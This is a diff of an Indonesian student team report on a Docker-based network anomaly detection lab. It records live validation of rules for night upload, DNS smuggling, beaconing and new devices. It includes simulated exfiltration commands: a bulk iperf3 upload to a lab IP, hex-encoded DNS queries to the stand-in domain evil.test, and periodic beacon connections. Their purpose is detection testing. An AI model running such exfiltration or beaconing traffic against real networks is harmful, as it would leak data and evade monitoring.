@@ -79,7 +79,7 @@ Docker tidak memiliki *port mirroring* fisik ala switch. Oleh karena itu, arsite
 | **Infra & Firewall** (`infra/`, `docker-compose.yml`) | M1 (`@zaro`) | 6 network Docker, `edge` (NAT `edge.nft`), `rtr` (routing + `firewall.nft` *default-deny* + `FW-DROP` logging), `up.sh`, `verify.sh`, NTP `chrony`. |
 | **Network Sensor** (`sensor/`) | M2 (`@Naeriz`) | Zeek membaca interface `mon0p` dengan `LogAscii::use_json = T`, `@load policy/protocols/conn/mac-logging` (memastikan `orig_l2_addr` terisi), rotasi log, dan dokumentasi budget disk. |
 | **Baseline & Anomaly Engine** (`engine/`) | M3 (`@Clouxyyy`) | SQLite flow store (`store.py`, ingest idempoten berdasarkan `uid`), baseline freeze (`baseline.py`: `p95` byte per pasangan + daftar MAC + `freeze_ts`), 4 detektor (`detect.py`) dengan *sliding window* beaconing (`3600 s`) dan dedup/cooldown (`900 s`), validasi skema (`tools/validate_alerts.py`). |
-| **Dashboard & Alerting** (`siem/`) | M4 (`@fill`) | Stack ringan **tanpa Wazuh**: `ntopng` (`:3000` + Redis sidecar) untuk graf *who-talks-to-whom* dan dashboard alert + *triage note*. *(Detail panel & screenshot dilengkapi setelah integrasi M4).* |
+| **Dashboard & Alerting** (`siem/`) | M4 (`@fill`) | **Opsi 1 (tanpa Wazuh):** **Loki + Promtail + Grafana** (`:3001`, dashboard *Network Flow Watch* membaca `data/alerts.jsonl` & `sensor/logs/conn*.log`) + **ntopng** (`:3000` + Redis sidecar) untuk graf *who-talks-to-whom*, serta format baku *triage note*. |
 | **Threat Intel & ATT&CK** (`threat-intel/`) | M5 (`@Bila`) | `enrich.py` untuk lookup IP eksternal ke AlienVault OTX / AbuseIPDB dengan cache, *graceful degradation* tanpa API key, snapshot lokal sebelum demo, dan pemetaan MITRE ATT&CK (`T1041`, `T1048.003`, `T1071`, `T1200`). |
 | **Simulation, Testing & Docs** (`tests/`, `docs/`) | M6 (`@mallikha`) | Fixture `gen_sample.py`, 4 skrip simulasi live (`tests/cards/`), `docs/security-policy.md`, `tests/README.md`, bantuan `infra/README.md`, validasi 1 alert per kartu, dan laporan ini. |
 
@@ -95,6 +95,13 @@ Ringkasan dari [`docs/security-policy.md`](../security-policy.md) yang tersinkro
 | **DNS smuggling** | `dns_smuggling` | `T1048.003` | Panjang label `> 50` **atau** entropi Shannon `> 3.5` **atau** `> 50` query / `300 s` per `(src, registrable_domain)` | True Positive |
 | **Beaconing** | `beaconing` | `T1071` | `>= 20` koneksi ke `dst` sama dalam *sliding window* `3600 s` dengan inter-arrival CV `< 0.2` | True Positive |
 | **New device** | `new_device` | `T1200` | MAC sumber (`orig_l2_addr`) belum ada di baseline setelah `freeze_ts` | True Positive |
+
+**Kebijakan Segmentasi & Cakupan Rule Per Zona (`policy/zones.yaml` v2 & `infra/firewall.nft`):**
+- **Properti Zona & Prinsip Firewall:** setiap zona memiliki `trust_level`, `role`, status `mirrored` (`mgmt` tidak di-mirror), dan daftar host; `rtr` menegakkan *default-deny* (`policy drop` + log `FW-DROP`) untuk seluruh `denied_flows` terstruktur (`internet → office/data`, seluruh zona data → `mgmt`, serta ICMP lintas zona).
+- **Cakupan `rule × zona` & Matriks Triage TP/FP:**
+  - `night_upload` & `beaconing`: sah untuk `src_zone ∈ {office, data, dmz}` → `dst_zone = internet`.
+  - `dns_smuggling`: sah untuk `src_zone ∈ {office, data, dmz}` → `dst_zone ∈ {dmz, internet}` (resolver `172.16.10.53` dikecualikan).
+  - `new_device`: sah **hanya** untuk `src_zone = office` → lintas zona (`dmz`/`data`/`internet`). Alert `new_device` yang berasal dari `internet` (seperti temuan live `203.0.113.66 → 172.16.10.10:22` jam `20:31:29 WIB`) diklasifikasikan secara deterministik sebagai **False Positive** dan dapat dicegah melalui tuning `NETSUMON_NEW_DEVICE_PREFIXES=192.168.10.`.
 
 **Kebijakan Anti-Flood, Pengecualian & Freeze:**
 - **Dedup/Cooldown:** 1 alert per `(rule, src, dst)` per bucket **15 menit** (`COOLDOWN_SECONDS = 900`); khusus `new_device` hanya 1 alert per MAC baru pada kemunculan pertama.
@@ -122,52 +129,56 @@ Pengujian terotomatisasi telah dijalankan secara lokal pada branch `feat/sim-and
 
 ---
 
-### 5.2 Validasi Live di VM Azure (Diisi Saat Integrasi Live)
+### 5.2 Validasi Live di VM Azure (`vm-netsumon-1`)
 
-#### Baseline (Trafik Normal ≥ 60 Menit)
-- **Perintah:** `python3 -m engine.cli ingest ...` → `python3 -m engine.cli baseline --freeze` → `python3 -m engine.cli detect`
-- **Hasil:** `[isi jumlah flow, jumlah MAC baseline, p95, dan konfirmasi 0 alert]`
-- **Bukti:** `[lampirkan screenshot dashboard baseline + output CLI]`
+#### Kondisi Operasional & Baseline Live
+- **Status Container (`docker compose ps`):** **13/13 container `Up`** (`rtr`, `edge`, `sensor` port `:3000`, `ntopng`, `ntopng-redis`, `engine`, `staff`, `web`, `dns`, `db`, `inet`, `ext`, `attacker`).
+- **Sinkronisasi Waktu (`chronyc tracking`):** Stratum `1`, offset `0.000000364 s` (sinkron).
+- **Status Baseline (`baseline.is_frozen`):** **`frozen = True`** pada `/data/netsumon.sqlite`.
+- **Verifikasi Firewall:** `staff -> web` ICMP `ping` diblokir (`100% packet loss`, *default-deny* `nftables`), sedangkan akses HTTP port 80 diizinkan sesuai `infra/firewall.nft`.
+- **Temuan QA & Perbaikan:** Pengujian `python3 tools/validate_alerts.py data/alerts.jsonl` menemukan ketidaksesuaian skema pada `threat-intel/enrich.py` saat me-skip IP internal (`missing checked_at; missing results`), yang kemudian langsung diperbaiki pada branch `feat/sim-and-docs` (`validate errors: []`, 20/20 unit test lulus).
 
 #### Kartu 1 — Night upload
 | Item | Isi |
 | :--- | :--- |
-| Perintah simulasi | `bash tests/cards/night_upload.sh` (`iperf3 -c 203.0.113.81 -p 5201 -n 80M` dari `staff`) |
-| Alert (`alerts.jsonl`) | `[tempel baris JSON alert live: time, src, dst, orig_bytes]` |
-| Bukti log & visual | `[potongan conn.log + screenshot dashboard]` |
-| Threat Intel | `[hasil OTX / AbuseIPDB dari M5]` |
+| Perintah simulasi | `bash tests/cards/night_upload.sh` (`iperf3 -c 203.0.113.81 -p 5201 -n 80M` dari `staff`, dijalankan asli pada jam malam WIB) |
+| Alert (`alerts.jsonl`) | `2026-12-17T22:02:25+07:00` · `192.168.10.10 -> 203.0.113.81:5201` · `83886117 bytes at 22:00 (threshold 20971520)` |
+| Bukti `conn.log` | `{"ts":1797498775.063353,"uid":"CaWiTzKRrpgzm1oq6","id.orig_h":"192.168.10.10","id.resp_h":"203.0.113.81","id.resp_p":5201,"proto":"tcp","orig_bytes":83886117,"orig_l2_addr":"0e:bb:6a:06:2a:4d"}` *(transfer iperf3 80.0 MBytes, 671 Mbits/s)* |
+| Threat Intel | `203.0.113.81` — OTX: `ok: true, pulses: 0`; AbuseIPDB: `ok: true, score: 0` (`malicious: false`, RFC 5737 IP lab) |
 | MITRE ATT&CK | `T1041` |
-| Triage Note | `night_upload \| true_positive \| transfer 80 MB di luar jam kerja (> 20 MB & 3x p95) \| T1041 \| [TI]` |
+| Triage Note | `night_upload \| true_positive \| transfer outbound 83,886,117 bytes (~80 MB) pada 22:02 WIB (di luar 06:00-22:00 & > 20 MB / 3x p95) \| T1041 \| OTX ok:true (0 pulses), AbuseIPDB ok:true (score 0)` |
 
 #### Kartu 2 — DNS smuggling
 | Item | Isi |
 | :--- | :--- |
-| Perintah simulasi | `docker exec -i staff python3 - < tests/cards/dns_smuggling.py` (30 query hex 60 char ke `evil.test` via `172.16.10.53`) |
-| Alert (`alerts.jsonl`) | `[tempel baris JSON alert live: time, src, dst, len, entropy]` |
-| Bukti log & visual | `[potongan dns.log + screenshot dashboard]` |
-| Threat Intel | `[hasil OTX / AbuseIPDB / catatan domain lab evil.test]` |
+| Perintah simulasi | `docker exec -i staff python3 - < tests/cards/dns_smuggling.py` (30 query hex 60 karakter ke `evil.test` via `172.16.10.53`) |
+| Alert (`alerts.jsonl`) | `2026-12-17T21:24:47+07:00` · `192.168.10.10 -> evil.test:53` · `label='54c87ead64dff18a9f4b05edf215de74b079798b' len=60 entropy=3.85` |
+| Bukti `dns.log` | `{"ts":1797496752.898965,"uid":"CLiatU1dWmUWvArWcl","id.orig_h":"192.168.10.10","id.resp_h":"172.16.10.53","id.resp_p":53,"proto":"udp","query":"19b95aa696e3377e1013e67e78a45447207cfd57650473cbd3d21901e807.evil.test","rcode_name":"NOERROR","answers":["203.0.113.81"]}` |
+| Threat Intel | `evil.test` — `skipped: "domain, not IP"`, `malicious: false` |
 | MITRE ATT&CK | `T1048.003` |
-| Triage Note | `dns_smuggling \| true_positive \| label 60 char & entropi > 3.5 ke evil.test \| T1048.003 \| [TI]` |
+| Triage Note | `dns_smuggling \| true_positive \| subdomain acak 60 char (len > 50) & entropi Shannon 3.85 (> 3.5) ke evil.test \| T1048.003 \| skipped (domain lab)` |
 
 #### Kartu 3 — Beaconing
 | Item | Isi |
 | :--- | :--- |
-| Perintah simulasi | `docker exec -i staff sh < tests/cards/beaconing.sh` (25 koneksi tiap 10 detik ke `203.0.113.81:80`) |
-| Alert (`alerts.jsonl`) | `[tempel baris JSON alert live: time, src, dst, conns, mean gap, cv]` |
-| Bukti log & visual | `[potongan conn.log + screenshot dashboard]` |
-| Threat Intel | `[hasil OTX / AbuseIPDB dari M5]` |
+| Perintah simulasi | `docker exec -i -e INTERVAL=2 staff sh < tests/cards/beaconing.sh` (25 koneksi HTTP berkala ke `203.0.113.81:80`) |
+| Alert (`alerts.jsonl`) | `2026-12-17T21:26:50+07:00` · `192.168.10.10 -> 203.0.113.81:80` · `20 conns in 3600s, mean gap 2.0s, cv 0.000` |
+| Bukti `conn.log` | 3 sampel berurutan (`conn.2026-12-17-08-00-00.log`): `ts=1797496598.70` (`uid=CkDwzz3UKcqKBHvfae`), `ts=1797496600.72` (`uid=C9IcA62EjWAHMFfh4d`), `ts=1797496602.74` (`uid=CJO8H44MpQPguvXjOl`) — interval sangat konstan (`CV = 0.000 < 0.2`) |
+| Threat Intel | `203.0.113.81` — OTX: `ok: true, pulses: 0`; AbuseIPDB: `ok: true, score: 0` (`malicious: false`, RFC 5737 IP lab) |
 | MITRE ATT&CK | `T1071` |
-| Triage Note | `beaconing \| true_positive \| >= 20 koneksi periodik dengan CV < 0.2 \| T1071 \| [TI]` |
+| Triage Note | `beaconing \| true_positive \| 20 koneksi periodik dalam window 3600s ke 203.0.113.81:80 dengan mean gap 2.0s & CV 0.000 (< 0.2) \| T1071 \| OTX ok:true (0 pulses), AbuseIPDB ok:true (score 0)` |
 
 #### Kartu 4 — New device
 | Item | Isi |
 | :--- | :--- |
-| Perintah simulasi | `bash tests/cards/new_device.sh` (container `intruder` MAC `02:42:0a:00:be:03` di `netsumon_office` → `http://172.16.10.10/`) |
-| Alert (`alerts.jsonl`) | `[tempel baris JSON alert live: time, src, dst, unseen MAC]` |
-| Bukti log & visual | `[potongan conn.log dengan orig_l2_addr + screenshot dashboard]` |
-| Threat Intel | `N/A (alamat internal 192.168.10.88)` |
+| Perintah simulasi | `NEW_MAC=02:42:0a:00:be:05 bash tests/cards/new_device.sh` (container `intruder` `192.168.10.88` / MAC `02:42:0a:00:be:05` di `netsumon_office` → `http://172.16.10.10/`) |
+| Alert (`alerts.jsonl`) | `2026-12-17T21:26:04+07:00` · `192.168.10.88 -> 172.16.10.10:80` · `unseen MAC 02:42:0a:00:be:05 first seen; 1 flows from 192.168.10.88` |
+| Bukti `conn.log` | `{"ts":1797498712.334582,"uid":"CqR6Fm1FuHKqCbgrf","id.orig_h":"192.168.10.88","id.resp_h":"172.16.10.10","id.resp_p":80,"proto":"tcp","service":"http","orig_bytes":88,"orig_l2_addr":"02:42:0a:00:be:03"}` *(sesi 16:11 WIB; sesi 21:26 WIB dengan MAC `02:42:0a:00:be:05` menghasilkan status `REACHED`)* |
+| Threat Intel | `172.16.10.10` — `skipped: "internal/non-routable IP"`, `malicious: false` |
 | MITRE ATT&CK | `T1200` |
-| Triage Note | `new_device \| true_positive \| MAC baru 02:42:0a:00:be:03 muncul lintas zona setelah freeze \| T1200 \| N/A` |
+| Triage Note | `new_device \| true_positive \| MAC baru 02:42:0a:00:be:05 berkomunikasi lintas zona (Office -> DMZ) setelah baseline freeze \| T1200 \| skipped (internal IP)` |
+
+*(Screenshot terminal & dashboard disimpan di `docs/report/screenshots/` untuk disisipkan sebelum ekspor PDF final.)*
 
 ---
 
